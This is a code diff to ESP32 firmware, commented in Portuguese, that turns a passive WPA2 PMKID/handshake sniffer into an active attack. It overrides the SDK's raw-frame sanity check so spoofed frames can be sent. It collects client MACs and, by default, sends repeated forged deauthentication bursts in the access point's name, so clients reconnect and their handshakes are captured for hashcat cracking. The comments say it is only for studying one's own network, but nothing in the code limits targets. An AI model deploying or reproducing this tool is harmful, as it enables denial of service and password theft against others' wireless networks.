@@ -1,13 +1,16 @@
 // ESPZcrack (Rede Wi-Fi): varredura de redes e captura de PMKID no modo monitor (promíscuo) do ESP32. Roda nativo:
 // o telefone só escolhe o alvo e guarda o hc22000; a quebra é feita no PC/celular (hashcat). Estudo da própria rede.
 //
-// Captura PASSIVA. Põe o ESP no canal do alvo em modo monitor e escuta os quadros EAPOL. Quando um aparelho se
-// conecta à rede alvo (conecte o seu para disparar), o ponto de acesso manda a mensagem 1 (M1) e o aparelho a
-// mensagem 2 (M2) do 4-way handshake. Dali saem dois materiais para o hashcat (formato hc22000):
+// Põe o ESP no canal do alvo em modo monitor e escuta os quadros EAPOL. Quando um aparelho se conecta à rede alvo,
+// o ponto de acesso manda a mensagem 1 (M1) e o aparelho a mensagem 2 (M2) do 4-way handshake. Dali saem dois
+// materiais para o hashcat (formato hc22000):
 //   - PMKID (WPA*01): o RSN PMKID KDE que o M1 costuma trazer; depende do roteador mandar.
 //   - Handshake (WPA*02): ANonce do M1 + SNonce/MIC/quadro EAPOL do M2; funciona em qualquer reconexão WPA2.
-// Pega os dois quando dá. Enquanto captura, o ESP sai do Wi-Fi de casa (redePausar) e o Bluetooth é desligado
-// (o controle fica pela USB ou a captura segue sozinha). Sem deauth (injeção exige lib modificada).
+// Pega os dois quando dá. Para o handshake aparecer sem reconectar à mão, a captura também pode DISPARAR DEAUTH
+// (opcional, ligado por padrão) nas estações da rede alvo: elas caem e reconectam, e o 4-way handshake passa pelo
+// monitor. É injeção de quadros 802.11 crua (ieee80211_raw_frame_sanity_check desligado + esp_wifi_80211_tx), SÓ
+// na própria rede — estudo autorizado. Enquanto captura, o ESP sai do Wi-Fi de casa (redePausar) e o Bluetooth é
+// desligado (o controle fica pela USB ou a captura segue sozinha).
 //
 // A VALIDAR NA BANCADA: a leitura dos quadros 802.11 depende do alvo; testar com uma rede do dono e ajustar.
 #include <WiFi.h>
@@ -17,6 +20,11 @@
 #include <string.h>
 
 #include "sistema.h"
+
+// O SDK do ESP32 tem uma checagem interna (símbolo fraco) que recusa quadros 802.11 com endereço de origem forjado,
+// barrando a injeção de deauth. Definir a nossa versão (símbolo forte) faz o linker usar esta, que libera o envio
+// cru. Técnica pública; escrita do zero (MIT). Só é consultada quando NÓS chamamos esp_wifi_80211_tx (na captura).
+extern "C" int ieee80211_raw_frame_sanity_check(int32_t, int32_t, int32_t) { return 0; }
 
 // ---------------------------------------------------------------- estado
 
@@ -50,6 +58,13 @@ static uint32_t capturaDesde = 0;
 static uint32_t capturaDuracaoS = 0;
 static uint32_t ultimoProgresso = 0;
 static uint32_t ligarEm = 0;  // quando ligar o monitor (0 = já ligado); dá tempo do "ok" chegar antes do BT cair
+
+// Deauth: estações do alvo vistas no monitor (deauth dirigido) e quando foi a última rajada.
+static bool usarDeauth = true;
+static uint8_t estacoes[CRACK_DEAUTH_ESTACOES][6];
+static std::atomic<int> nEstacoes{0};
+static uint32_t ultimoDeauth = 0;
+static std::atomic<uint32_t> deauthEnviados{0};
 
 bool crackOcupado() { return fase.load(std::memory_order_acquire) != Fase::OCIOSO; }
 bool crackCapturando() { return fase.load(std::memory_order_acquire) == Fase::CAPTURANDO; }
@@ -131,6 +146,20 @@ static void mandarVarredura() {
 
 // ---------------------------------------------------------------- modo monitor
 
+// Guarda o MAC de uma estação do alvo (para deauth dirigido). Roda na tarefa do Wi-Fi, sob o crackMux.
+static void lembrarEstacao(const uint8_t *sta) {
+  portENTER_CRITICAL(&crackMux);
+  int n = nEstacoes.load(std::memory_order_relaxed);
+  bool achou = false;
+  for (int i = 0; i < n; i++)
+    if (memcmp(estacoes[i], sta, 6) == 0) { achou = true; break; }
+  if (!achou && n < CRACK_DEAUTH_ESTACOES) {
+    memcpy(estacoes[n], sta, 6);
+    nEstacoes.store(n + 1, std::memory_order_relaxed);
+  }
+  portEXIT_CRITICAL(&crackMux);
+}
+
 // Roda na tarefa do Wi-Fi: só olha o quadro, extrai o material e marca. Nada de registrar()/alocar aqui.
 // Campos do EAPOL-Key (a partir de `key`): descType(1) keyInfo(2) keyLen(2) replay(8) nonce(32) iv(16) rsc(8)
 // id(8) mic(16) keyDataLen(2) keyData(...). Logo: nonce em key+13, MIC em key+77, keyDataLen em key+93.
@@ -158,6 +187,8 @@ static void aoReceber(void *buf, wifi_promiscuous_pkt_type_t tipo) {
   else { bssid = a3; sta = a1; }
   if (memcmp(bssid, alvoBssid, 6) != 0) return;        // não é da rede alvo
   doAlvo.fetch_add(1, std::memory_order_relaxed);
+  // Lembra a estação (unicast) do alvo para mirar o deauth; broadcast/multicast (bit 0 do 1º octeto) não serve.
+  if (usarDeauth && !(sta[0] & 0x01)) lembrarEstacao(sta);
 
   // LLC/SNAP do EAPOL: AA AA 03 00 00 00 88 8E
   static const uint8_t snap[] = {0xAA, 0xAA, 0x03, 0x00, 0x00, 0x00, 0x88, 0x8E};
@@ -258,6 +289,40 @@ static void monitorDesligar() {
   bleRetomar();
 }
 
+// ---------------------------------------------------------------- deauth
+
+// Monta e injeta um quadro de deauth (gerência, subtipo 0xC0): o AP (origem) manda a estação de destino sair.
+// Quadro = cabeçalho 802.11 (24) + motivo (2). addr1 destino, addr2/addr3 = BSSID do alvo. Roda na tarefa do loop.
+static void enviarDeauth(const uint8_t *destino, uint16_t motivo) {
+  uint8_t q[26];
+  q[0] = 0xC0; q[1] = 0x00;          // frame control: gerência, subtipo deauth
+  q[2] = 0x00; q[3] = 0x00;          // duração
+  memcpy(q + 4, destino, 6);         // addr1: estação (ou broadcast)
+  memcpy(q + 10, alvoBssid, 6);      // addr2: origem = AP
+  memcpy(q + 16, alvoBssid, 6);      // addr3: BSSID
+  q[22] = 0x00; q[23] = 0x00;        // sequência (o rádio preenche)
+  q[24] = motivo & 0xFF;             // motivo (little-endian)
+  q[25] = (motivo >> 8) & 0xFF;
+  if (esp_wifi_80211_tx(WIFI_IF_STA, q, sizeof q, false) == ESP_OK)
+    deauthEnviados.fetch_add(1, std::memory_order_relaxed);
+}
+
+// Uma rajada: broadcast (pega estações ociosas) + dirigido a cada estação vista do alvo. Motivo 0x07 (Class-3 frame
+// from nonassociated STA), o que os roteadores usam para expulsar. Não derruba a captura — o monitor segue ouvindo.
+static void mandarDeauthRajada() {
+  static const uint8_t BROADCAST[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+  uint8_t locais[CRACK_DEAUTH_ESTACOES][6];
+  int n;
+  portENTER_CRITICAL(&crackMux);
+  n = nEstacoes.load(std::memory_order_relaxed);
+  if (n) memcpy(locais, estacoes, (size_t)n * 6);
+  portEXIT_CRITICAL(&crackMux);
+  for (int r = 0; r < CRACK_DEAUTH_RAJADA; r++) {
+    enviarDeauth(BROADCAST, 0x0007);
+    for (int i = 0; i < n; i++) enviarDeauth(locais[i], 0x0007);
+  }
+}
+
 // ---------------------------------------------------------------- captura
 
 static void progresso() {
@@ -265,6 +330,8 @@ static void progresso() {
   j["pacotes"] = pacotes.load(std::memory_order_relaxed);
   j["doAlvo"] = doAlvo.load(std::memory_order_relaxed);
   j["eapol"] = eapols.load(std::memory_order_relaxed);
+  j["deauth"] = deauthEnviados.load(std::memory_order_relaxed);
+  j["estacoes"] = nEstacoes.load(std::memory_order_relaxed);
   j["segundos"] = (millis() - capturaDesde) / 1000;
   j["rodando"] = true;
   evento("crack", "progresso", j);
@@ -346,10 +413,11 @@ static void resultado() {
                      : hs         ? "handshake capturado"
                      : pm         ? "PMKID capturado"
                                   : "nada capturado";
-  registrar("ESPZcrack: %s (%lu pacotes, %lu do alvo, %lu EAPOL)", resTxt,
+  registrar("ESPZcrack: %s (%lu pacotes, %lu do alvo, %lu EAPOL, %lu deauth)", resTxt,
             (unsigned long)pacotes.load(std::memory_order_relaxed),
             (unsigned long)doAlvo.load(std::memory_order_relaxed),
-            (unsigned long)eapols.load(std::memory_order_relaxed));
+            (unsigned long)eapols.load(std::memory_order_relaxed),
+            (unsigned long)deauthEnviados.load(std::memory_order_relaxed));
   temResultado = true;  // reenvia a quem reconectar (o BLE pode ter caído durante a captura)
   terminar();
 }
@@ -396,13 +464,17 @@ bool chamarCrack(const char *fn, Args a, JsonVariant valor, String &erro) {
     if (canal < 1 || canal > 14) return erro = "Canal inválido", false;
     strlcpy(alvoSsid, ssid, sizeof alvoSsid);
     alvoCanal = canal;
+    usarDeauth = a[3] | true;  // deauth liga por padrão; o app pode mandar false para captura passiva
     portENTER_CRITICAL(&crackMux);
     achouPmkid.store(false, std::memory_order_release);
     achouHandshake.store(false, std::memory_order_release);
     temM1.store(false, std::memory_order_release);
     hsEapolLen = 0;
     pmkidEm.store(0, std::memory_order_release);
+    nEstacoes.store(0, std::memory_order_release);
     portEXIT_CRITICAL(&crackMux);
+    ultimoDeauth = 0;
+    deauthEnviados.store(0, std::memory_order_relaxed);
     temResultado = false;
     pacotes.store(0, std::memory_order_relaxed);
     doAlvo.store(0, std::memory_order_relaxed);
@@ -414,12 +486,14 @@ bool chamarCrack(const char *fn, Args a, JsonVariant valor, String &erro) {
     // app; o monitor liga no próximo cuidarCrack, depois de ligarEm. Aí o BT cai e a captura segue sozinha.
     ligarEm = millis() + 1500;
     fase.store(Fase::CAPTURANDO, std::memory_order_release);
-    registrar("ESPZcrack: alvo %s (canal %d); o Bluetooth vai cair para capturar", ssid, canal);
+    registrar("ESPZcrack: alvo %s (canal %d)%s; o Bluetooth vai cair para capturar", ssid, canal,
+              usarDeauth ? " com deauth" : "");
     {
       JsonDocument j;
       j["ssid"] = alvoSsid;
       j["canal"] = alvoCanal;
       j["segundos"] = CRACK_CAPTURA_MAX_S;
+      j["deauth"] = usarDeauth;
       evento("crack", "capturando", j);
     }
     valor["ok"] = true;
@@ -462,6 +536,11 @@ void cuidarCrack() {
     if (achouPmkid.load(std::memory_order_acquire)) {
       uint32_t pEm = pmkidEm.load(std::memory_order_acquire);
       if (pEm && millis() - pEm > 4000) return resultado();
+    }
+    // Dispara deauth de tempos em tempos para as estações do alvo caírem e reconectarem (o handshake passa no monitor).
+    if (usarDeauth && millis() - ultimoDeauth >= CRACK_DEAUTH_INTERVALO_MS) {
+      ultimoDeauth = millis();
+      mandarDeauthRajada();
     }
     if ((millis() - capturaDesde) / 1000 >= CRACK_CAPTURA_MAX_S) return resultado();
     if (millis() - ultimoProgresso > 1000) { ultimoProgresso = millis(); progresso(); }
